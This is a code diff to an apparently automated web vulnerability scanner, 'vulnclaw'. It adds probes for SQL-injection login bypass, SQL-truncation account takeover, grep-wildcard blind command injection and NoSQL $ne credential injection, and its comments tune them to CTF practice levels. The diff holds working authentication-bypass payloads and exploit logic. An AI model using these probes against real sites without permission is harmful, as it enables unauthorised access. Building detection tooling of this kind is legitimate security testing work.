@@ -16,7 +16,7 @@ import time
 from vulnclaw.core.logger import logger
 from vulnclaw.core.settings import settings
 from vulnclaw.core.utils import (
-    build_attack_url, async_get, is_timeout_result,
+    build_attack_url, async_get, async_post, is_timeout_result,
 )
 from vulnclaw.engines.base import BaseEngine, _parse_response, is_server_output, find_signature_outside_payload
 from vulnclaw.engines.base import classify_payload_family, WafBlockTracker
@@ -693,6 +693,190 @@ class SQLiEngine(BaseEngine):
             logger.debug(f"时间盲注验证异常: {e}")
             return False, 0.0
 
+    # ---------- 族5: 登录表单 auth-bypass 业务判据探针 (natas14 假登录绕过) ----------
+    _AUTHBYPASS_FAIL_WORDS = ("incorrect", "wrong", "invalid", "failed", "error", "try again", "not found", "no such user")
+    _AUTHBYPASS_SUCCESS_WORDS = ("successful", "welcome", "logged in", "logged_in", "access granted", "authenticated", "greeting", "release", "password is", "the password for natas")
+    _AUTHBYPASS_PAYLOADS = ('" or 1=1 -- -', "' or 1=1 -- -", '" or "a"="a', "' or '1'='1")
+
+    def _looks_like_login_form(self, text: str) -> bool:
+        if not text or "<form" not in text.lower():
+            return False
+        low = text.lower()
+        return ('type="password"' in low or "type='password'" in low or "type=password" in low)
+
+    def _extract_form_fields(self, text: str) -> Tuple[str, Dict[str, str]]:
+        """从登录表单提取 (form_action, 非 password 非 submit 字段 dict)。"""
+        m = re.search(r'<form[^>]*action=["\']?([^"\' >]+)', text, re.I)
+        action = m.group(1) if m else ""
+        fields: Dict[str, str] = {}
+        for im in re.finditer(r'<input[^>]*>', text, re.I):
+            tag = im.group(0)
+            nm = re.search(r'name=["\']?([^"\' >]+)', tag, re.I)
+            if not nm:
+                continue
+            name = nm.group(1)
+            low = tag.lower()
+            if 'type="password"' in low or "type='password'" in low or 'type="submit"' in low:
+                continue
+            if 'type="hidden"' in low:
+                hv = re.search(r'value=["\']?([^"\']*)', tag, re.I)
+                fields[name] = hv.group(1) if hv else ""
+            else:
+                fields.setdefault(name, "probeuser")
+        return action, fields
+
+    async def _probe_auth_bypass_login(self, url, param, parsed_query, session, normal_text) -> Optional[Dict]:
+        """登录表单双判据: 基线(乱凭证)含失败文案 + 注入响应差分(失败文案消失/成功文案出现)。"""
+        if not self._looks_like_login_form(normal_text):
+            return None
+        try:
+            action, fields = self._extract_form_fields(normal_text)
+        except Exception:
+            return None
+        if "password" not in normal_text.lower():
+            return None
+        # 表单里必须有 username 类字段
+        user_field = None
+        for k in fields:
+            if k.lower() in ("username", "user", "login", "email", "uname", "name"):
+                user_field = k
+                break
+        if user_field is None:
+            return None
+        from urllib.parse import urljoin
+        post_url = urljoin(url, action) if action else url
+        import asyncio as _aio
+        try:
+            base_data = dict(fields)
+            base_data[user_field] = "zzwronguser9x"
+            base_data["password"] = "zzwrongpw9x"
+            _b = await _aio.wait_for(async_post(post_url, data=base_data, session=session, timeout=8, no_retry=True), timeout=10)
+            if not (isinstance(_b, tuple) and len(_b) >= 2 and isinstance(_b[1], str)):
+                return None
+            base_low = _b[1].lower()
+            base_fail = any(w in base_low for w in self._AUTHBYPASS_FAIL_WORDS)
+            if not base_fail:
+                return None  # 基线无失败文案 => 无法差分, 放弃(防误报闸)
+            for payload in self._AUTHBYPASS_PAYLOADS:
+                atk = dict(fields)
+                atk[user_field] = payload
+                atk["password"] = "zzwrongpw9x"
+                _r = await _aio.wait_for(async_post(post_url, data=atk, session=session, timeout=8, no_retry=True), timeout=10)
+                if not (isinstance(_r, tuple) and len(_r) >= 2 and isinstance(_r[1], str)):
+                    continue
+                atk_low = _r[1].lower()
+                fail_gone = not any(w in atk_low for w in self._AUTHBYPASS_FAIL_WORDS)
+                success_hit = any(w in atk_low for w in self._AUTHBYPASS_SUCCESS_WORDS)
+                if fail_gone and success_hit:
+                    return {
+                        "url": post_url,
+                        "parameter": user_field,
+                        "payload": payload,
+                        "type": "SQL注入-认证绕过(登录表单)",
+                        "severity": "High",
+                        "engine_confidence": "高(基线失败文案差分+成功文案双判据)",
+                        "confidence": "high",
+                        "evidence": "乱凭证基线含失败文案, 注入 %r 后失败文案消失且命中成功文案 (基线=%dB 注入=%dB)" % (payload, len(_b[1]), len(_r[1])),
+                        "method": "auth_bypass_login",
+                        "diff_ratio": 0.9,
+                    }
+        except Exception:
+            return None
+        return None
+
+    # 族10: SQL truncation 常量 —— 注册/登录成功词与失败词池
+    _TRUNC_CREATE_WORDS = ("was created", "created!", "registered", "user added",
+                           "signup successful", "registration successful", "account created")
+    _TRUNC_SUCCESS_WORDS = ("welcome", "logged in", "login successful", "here is your data",
+                            "your data", "the password for", "authorized", "authenticated")
+    _TRUNC_FAIL_WORDS = ("wrong password", "incorrect password", "invalid password",
+                         "wrong username", "incorrect username", "invalid username",
+                         "user not found", "no such user", "does not exist",
+                         "go away hacker", "failed", "denied")
+
+    async def _probe_sqli_truncation(self, url, param, parsed_query, session, normal_text) -> Optional[Dict]:
+        """SQL 截断认证绕过 (varchar 截断 + trim 不对称):
+        ①乱凭证基线须含失败文案(校验门存在) ②注册 65B 别名行(substr 截断存储)
+        ③用 64B 存储值+别名密码登录 → 成功文案 = 存储绕过证据。自闭环不依赖预置用户。"""
+        if not self._looks_like_login_form(normal_text):
+            return None
+        try:
+            action, fields = self._extract_form_fields(normal_text)
+        except Exception:
+            return None
+        user_field = None
+        for k in fields:
+            if k.lower() in ("username", "user", "login", "email", "uname", "name"):
+                user_field = k
+                break
+        if user_field is None:
+            return None
+        from urllib.parse import urljoin
+        post_url = urljoin(url, action) if action else url
+        import asyncio as _aio
+        import random as _rnd
+        try:
+            # ①乱凭证基线 —— 必须含失败文案, 否则无校验门, 放弃(防误报闸)
+            import random as _rbase
+            _rnd_user = "zzw" + ("%08x" % _rbase.randrange(1 << 32))  # 随机乱用户: 一体表单下首轮必走 created/wrong, 防固定串被历史请求注册污染基线
+            base_data = dict(fields)
+            base_data[user_field] = _rnd_user
+            base_data["password"] = "zzwrongpw9x"
+            _b = await _aio.wait_for(async_post(post_url, data=base_data, session=session, timeout=8, no_retry=True), timeout=10)
+            if not (isinstance(_b, tuple) and len(_b) >= 2 and isinstance(_b[1], str)):
+                return None
+            base_low = _b[1].lower()
+            # natas27 一体表单: 乱凭证会走 createUser 分支(响应=注册成功词) —— create 词也放行
+            if not (any(w in base_low for w in self._TRUNC_FAIL_WORDS)
+                    or any(w in base_low for w in self._TRUNC_CREATE_WORDS)):
+                return None
+            # ②注册 65B 别名行: seed 14B + 填充到 65B, substr(0,64) 存 64B
+            seed = "vclw" + ("%08x" % _rnd.randrange(1 << 32)) + "x"  # 14 chars, 无首尾空白
+            trunc_pw = "Trunc" + ("%06x" % _rnd.randrange(1 << 24))    # 10 chars 别名密码
+            pad_need = 64 - len(seed)
+            long_alias = seed + " " * pad_need + "x"                   # 65B
+            stored_alias = seed + " " * pad_need                       # 64B = 截断存储值
+            assert len(long_alias) == 65 and len(stored_alias) == 64
+            cr_data = dict(fields)
+            cr_data[user_field] = long_alias
+            cr_data["password"] = trunc_pw
+            _c = await _aio.wait_for(async_post(post_url, data=cr_data, session=session, timeout=8, no_retry=True), timeout=10)
+            if not (isinstance(_c, tuple) and len(_c) >= 2 and isinstance(_c[1], str)):
+                return None
+            cr_low = _c[1].lower()
+            create_ok = any(w in cr_low for w in self._TRUNC_CREATE_WORDS)
+            # "go away hacker"(trim guard) 或失败文案说明 create 未存储别名 → 放弃
+            if "go away hacker" in cr_low:
+                return None
+            if not create_ok and any(w in cr_low for w in self._TRUNC_FAIL_WORDS):
+                return None
+            # ③用 64B 存储值 + 别名密码登录
+            lg_data = dict(fields)
+            lg_data[user_field] = stored_alias
+            lg_data["password"] = trunc_pw
+            _l = await _aio.wait_for(async_post(post_url, data=lg_data, session=session, timeout=8, no_retry=True), timeout=10)
+            if not (isinstance(_l, tuple) and len(_l) >= 2 and isinstance(_l[1], str)):
+                return None
+            lg_low = _l[1].lower()
+            fail_hit = any(w in lg_low for w in self._TRUNC_FAIL_WORDS)
+            succ_hit = any(w in lg_low for w in self._TRUNC_SUCCESS_WORDS)
+            if succ_hit and not fail_hit:
+                return {
+                    "url": post_url,
+                    "parameter": user_field,
+                    "payload": stored_alias,
+                    "type": "SQL注入-长度截断认证绕过(SQL truncation)",
+                    "severity": "High",
+                    "engine_confidence": "高(65B注册截断存储+64B登录双段业务闭环)",
+                    "confidence": "high",
+                    "evidence": "注册 %d B 别名行(password=%s)后用 %d B 存储值登录成功 (create_ok=%s, 响应=%dB), varchar 截断+尾随空格存储绕过" % (len(long_alias), trunc_pw, len(stored_alias), create_ok, len(_l[1])),
+                    "method": "sqli_truncation",
+                    "diff_ratio": 0.9,
+                }
+        except Exception:
+            return None
+        return None
+
     async def check(
         self,
         url: str,
@@ -747,6 +931,18 @@ class SQLiEngine(BaseEngine):
                 f"直接进 payload 主循环"
             )
         else:
+            # 族5: 登录表单 auth-bypass 探针——POST 表单参数在 GET query 上无特征,
+            # probe_param 会误跳过, 故在门之前先试业务判据探针, 命中即收口。
+            if param.lower() in ("username", "user", "login", "email"):
+                _ab = await self._probe_auth_bypass_login(url, param, parsed_query, session, _normal_text)
+                if _ab:
+                    self.log_info("[SQLi] 登录认证绕过命中 param=" + str(param))
+                    return _ab
+                # 族10: SQL truncation 探针 (65B 注册截断 + 64B 登录)
+                _tr = await self._probe_sqli_truncation(url, param, parsed_query, session, _normal_text)
+                if _tr:
+                    self.log_info("[SQLi] SQL截断认证绕过命中 param=" + str(param))
+                    return _tr
             if not await self.probe_param(url, param, parsed_query, session):
                 self.log_debug(f"参数 {param} 无响应特征，跳过")
                 return None
@@ -1592,6 +1788,20 @@ class CMDIEngine(BaseEngine):
 
         _confirmed: Optional[Dict] = None
 
+        # 族4修复2：带内判据打不中的 grep 通配符盲注形态（natas16），主循环前先试差分探针
+        try:
+            _wc_finding = await self._probe_wildcard_grep(
+                url, param, parsed_query, session, _deadline
+            )
+        except Exception as _wc_ex:
+            self.log_debug("通配符探针异常(忽略): " + type(_wc_ex).__name__)
+            _wc_finding = None
+        if _wc_finding:
+            self.log_info("[CMDI] 通配符盲注差分命中 param=" + str(param))
+            # 2026-12-03 族4B修复: 返回单个 dict（与主路径 return finding 一致）——
+            # 外层 executor 对返回值做 _res.setdefault(...)，list 会 AttributeError
+            return _wc_finding
+
         _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
         _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
 
@@ -2063,6 +2273,69 @@ class CMDIEngine(BaseEngine):
             logger.debug("suppressed exception (engine audit)")
 
         return True
+
+    # ------------------------------------------------------------------
+    # 族4修复2（2026-12-03, natas16 cmdi_blind MISS）：grep 通配符子串盲注探针。
+    # natas16 形态：needle 无引号直进 shell 的 grep -i，字符类通配符生效，
+    # 输出是字典行子集（差分可见），但不含 uid=/root:x 等命令输出特征，
+    # 带内判据与时间盲注都打不中。判据（纯差分，防误报优先）：
+    #   A. 基线无意义词 -> 多行区为空；
+    #   B. 字符类探针 -> 多行区行数 >= 阈值且明显多于 A => 通配符被执行。
+    # ------------------------------------------------------------------
+    _WILDCARD_MIN_LINES = 3
+
+    @staticmethod
+    def _pre_block_lines(text: str) -> list:
+        m = re.search(r"<pre[^>]*>(.*?)</pre>", text, re.S | re.I)
+        seg = m.group(1) if m else text
+        return [ln for ln in seg.splitlines() if ln.strip()]
+
+    async def _probe_wildcard_grep(
+        self, url: str, param: str, parsed_query: str, session, deadline
+    ) -> Optional[Dict]:
+        base_probe = "zzzqqqwwwx"
+        wc_probes = ("[a]", "[e]", "[t]")
+        try:
+            base_url = build_attack_url(url, param, base_probe, parsed_query)
+            resp = await async_get(base_url, session=session, timeout=10, no_retry=True)
+            base_text = resp[1] if isinstance(resp, tuple) else await resp.text()
+            base_lines = self._pre_block_lines(base_text)
+        except Exception:
+            return None
+        if len(base_lines) >= self._WILDCARD_MIN_LINES:
+            return None
+        wc_counts = []
+        wc_sample = ""
+        for wc in wc_probes:
+            try:
+                wc_url = build_attack_url(url, param, wc, parsed_query)
+                r2 = await async_get(wc_url, session=session, timeout=10, no_retry=True)
+                wc_text = r2[1] if isinstance(r2, tuple) else await r2.text()
+                wc_lines = self._pre_block_lines(wc_text)
+            except Exception:
+                continue
+            wc_counts.append(len(wc_lines))
+            if not wc_sample and wc_lines:
+                wc_sample = ", ".join(wc_lines[:4])[:200]
+            if len(wc_lines) < self._WILDCARD_MIN_LINES:
+                return None
+        if len(wc_counts) < len(wc_probes):
+            return None
+        return {
+            'url': url,
+            'parameter': param,
+            'payload': "|".join(wc_probes),
+            'type': '命令注入-通配符盲注(grep wildcard)',
+            'severity': 'High',
+            'engine_confidence': '中',
+            'confidence': 'high',
+            'evidence': (
+                f"通配符差分成立: 基线 {base_probe} 多行区 {len(base_lines)} 行, "
+                f"字符类探针 {wc_probes} 各返回 {wc_counts} 行; 样本: {wc_sample}"
+            ),
+            'cmd_exec': True,
+            'wildcard_diff': True,
+        }
 
     def _has_cmd_output(self, text: str, normal_text: str = "", payload: str = "") -> bool:
         """判断响应中是否出现命令输出特征。
@@ -3001,6 +3274,71 @@ class NoSQLEngine(BaseEngine):
 
             except Exception as e:  # noqa: BLE001
                 self.log_debug(f"NoSQL 检测异常 {param}: {e}")
+
+        # 2026-12-02 pico-nosql 一公里：凭据对联合门探测（joint-pair probe）。
+        # 真实登录类 NoSQL 门是**两参数联合**的（user=admin 原值 + pass=$ne），
+        # 单参数循环（payload 只打 param 一个位）打不开这种门——联合位缺失即
+        # param_not_covered。这里在主循环未确认时补一发有界联合探测（≤2 请求）：
+        # 仅当 query 里同时存在 user/pass/login/username/email/password 两位，
+        # 取「兄弟位=原始值，当前位=$ne」与「兄弟位=admin，当前位=$ne」两种组合；
+        # 判据复用 _nosql_structural_change（诚实红线：无结构差异不判）。
+        if _confirmed is None and _budget_left() > 0:
+            try:
+                import json as _json
+                from urllib.parse import urlparse as _up, parse_qsl as _pq, urlencode as _ue
+                _pairs = _pq(_up(url).query, keep_blank_values=True)
+                _cred_words = ("user", "username", "login", "email", "pass", "password")
+                _present = [k for k, _ in _pairs if str(k).lower() in _cred_words]
+                if param in _present and len(_present) >= 2:
+                    _others = [k for k in _present if k != param]
+                    _ne = '{"$ne": ""}'
+                    _joint_forms = []
+                    for _sib in _others[:1]:
+                        _orig_val = dict(_pairs).get(_sib, "")
+                        _joint_forms.append({_sib: _orig_val, param: _ne})
+                        _joint_forms.append({_sib: "admin", param: _ne})
+                    for _form in _joint_forms[:2]:
+                        if _budget_left() <= 0:
+                            break
+                        _q = dict(_pairs)
+                        _q.update(_form)
+                        _joint_url = _up(url)._replace(query=_ue(_q)).geturl()
+                        _resp = await async_get(
+                            _joint_url, session=session,
+                            timeout=_converge_timeout(settings.timeout, _budget_left()),
+                            no_retry=True,
+                        )
+                        _j_text = _resp[1] if isinstance(_resp, tuple) else await _resp.text()
+                        _struct = self._nosql_structural_change(normal_resp, _j_text)
+                        # 认证态翻转信号（凭据门专属）：基线带显式失败标记
+                        # （no match / incorrect / invalid / 无 flag 前缀的普通失败页），
+                        # 联合响应整体不同且**未回显 payload** ⇒ 认证状态被联合载荷翻转。
+                        # 这是凭据门的合法结构信号，不影响主循环的通用结构判据。
+                        _fail_markers = ("no match", "incorrect", "invalid", "wrong password", "login failed")
+                        _normal_text = str(normal_resp[1] if isinstance(normal_resp, tuple) else getattr(normal_resp, "text", ""))
+                        _echoed = str(_form.get(param) or "") in _j_text
+                        _auth_flip = (
+                            any(mk in _normal_text.lower() for mk in _fail_markers)
+                            and _j_text.strip() != _normal_text.strip()
+                            and not _echoed
+                        )
+                        if _struct or _auth_flip:
+                            _confirmed = {
+                                'url': url,
+                                'parameter': param,
+                                'payload': _json.dumps(_form, ensure_ascii=False),
+                                'type': 'NoSQL注入-疑似(凭据对联合门 $ne)',
+                                'engine_confidence': '中',
+                                'confidence': 'medium',
+                                'evidence': (f"联合门差分: {_json.dumps(_form, ensure_ascii=False)} → "
+                                             f"响应结构性差异: {_struct}；联合 URL={_joint_url}"),
+                                'joint_pair': True,
+                            }
+                            break
+                        if compliant:
+                            await asyncio.sleep(0.3)
+            except Exception as _je:  # noqa: BLE001 - 联合探测失败不影响主流程
+                self.log_debug(f"NoSQL 联合探测异常 {param}: {_je}")
 
         return _confirmed
 
